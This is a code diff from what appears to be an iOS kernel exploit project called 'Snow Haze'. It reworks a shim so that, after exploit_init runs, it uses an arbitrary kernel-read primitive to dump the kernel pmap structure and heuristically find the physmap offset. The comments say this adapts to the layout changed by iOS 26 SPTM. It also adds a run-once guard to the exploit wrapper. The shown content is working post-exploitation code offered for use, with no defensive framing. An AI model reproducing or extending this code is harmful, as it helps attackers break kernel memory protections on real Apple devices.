@@ -43,6 +43,7 @@ struct system_info gSystemInfo = {0};
 
 uint64_t g_physmap_offset = 0;
 uint64_t g_kernel_slide_ext = 0;
+uint64_t g_kernel_ttep = 0;
 
 /* silentIO.m entry point */
 extern int exploit_init(const char *flavor);
@@ -117,22 +118,59 @@ static int discover_physmap(void) {
     }
     snow_log("[shim] kernel_pmap = %llx", (unsigned long long)kpmap_ptr);
 
-    uint64_t tte = shim_kread64(kpmap_ptr + KOFF_PMAP_TTE);
-    uint64_t ttep = shim_kread64(kpmap_ptr + KOFF_PMAP_TTEP);
-    snow_log("[shim] kernel_pmap->tte  = %llx (KVA)", (unsigned long long)tte);
-    snow_log("[shim] kernel_pmap->ttep = %llx (PA)", (unsigned long long)ttep);
+    /* Scan pmap struct — iOS 26 SPTM reorganized the layout.
+     * We look for a pair (tte KVA, ttep PA) where:
+     *   - tte >= 0xfffffff000000000  (kernel VA)
+     *   - ttep is a DRAM PA (0x100000000..0x800000000 range)
+     *   - tte > ttep  (physmap offset is positive)
+     *   - the pair is within 64 bytes of each other */
+    #define PMAP_SCAN_SLOTS 32
+    uint64_t vals[PMAP_SCAN_SLOTS];
 
-    if (!tte || !ttep || ttep > tte) {
-        snow_log("[shim] FAIL: invalid tte/ttep");
-        return -1;
+    snow_log("[shim] pmap struct dump (first 0x100 bytes):");
+    for (int i = 0; i < PMAP_SCAN_SLOTS; i++) {
+        vals[i] = shim_kread64(kpmap_ptr + (uint64_t)i * 8);
+        snow_log("[shim]   +0x%02x = %016llx", i * 8, (unsigned long long)vals[i]);
     }
 
-    g_physmap_offset = tte - ttep;
-    snow_log("[shim] physmap_offset = %llx", (unsigned long long)g_physmap_offset);
+    #define IS_KVA(x)  ((x) >= 0xfffffff000000000ULL)
+    #define IS_DRAM(x) ((x) >= 0x100000000ULL && (x) < 0x800000000ULL)
 
-    uint64_t verify = shim_kread64(shim_phystokv(ttep));
-    snow_log("[shim] verify round-trip: kread64(phystokv(ttep)) = %llx", (unsigned long long)verify);
-    return 0;
+    /* Search: tte at slot i, ttep at slot j (|i-j| <= 4) */
+    for (int i = 0; i < PMAP_SCAN_SLOTS; i++) {
+        if (!IS_KVA(vals[i])) continue;
+        uint64_t tte = vals[i];
+        int jmin = (i > 4) ? i - 4 : 0;
+        int jmax = (i + 5 < PMAP_SCAN_SLOTS) ? i + 5 : PMAP_SCAN_SLOTS;
+        for (int j = jmin; j < jmax; j++) {
+            if (j == i) continue;
+            if (!IS_DRAM(vals[j])) continue;
+            uint64_t ttep = vals[j];
+            if (tte <= ttep) continue;
+            uint64_t offset = tte - ttep;
+            /* Sanity: physmap offset should be 0xfffffff000000000 ± reasonable delta */
+            if (offset < 0xffffffee00000000ULL) continue;
+
+            snow_log("[shim] FOUND: tte=%llx (+0x%x) ttep=%llx (+0x%x)",
+                     (unsigned long long)tte, i * 8,
+                     (unsigned long long)ttep, j * 8);
+            g_physmap_offset = offset;
+            g_kernel_ttep = ttep;
+            snow_log("[shim] physmap_offset = %llx", (unsigned long long)offset);
+
+            /* Verify round-trip */
+            uint64_t verify = shim_kread64(ttep + offset);
+            snow_log("[shim] verify: kread64(phystokv(ttep)) = %llx",
+                     (unsigned long long)verify);
+            return 0;
+        }
+    }
+
+    snow_log("[shim] FAIL: no tte/ttep pair found in pmap struct");
+    return -1;
+    #undef IS_KVA
+    #undef IS_DRAM
+    #undef PMAP_SCAN_SLOTS
 }
 
 /* ---- Device check ---- */
@@ -150,12 +188,20 @@ bool snow_check_device(char *out_info, int out_len) {
 
 /* ---- Exploit wrapper ---- */
 
+static int g_exploit_done = 0;
+
 int snow_run_exploit(void) {
     snow_log("========================================");
     snow_log("Snow Haze — Kernel Exploit");
     snow_log("========================================");
 
+    if (g_exploit_done) {
+        snow_log("[exploit] already ran — reboot required to retry");
+        return -99;
+    }
+
     int r = exploit_init("default");
+    g_exploit_done = 1;
     if (r != 0) {
         snow_log("[exploit] FAILED: %d", r);
         return r;
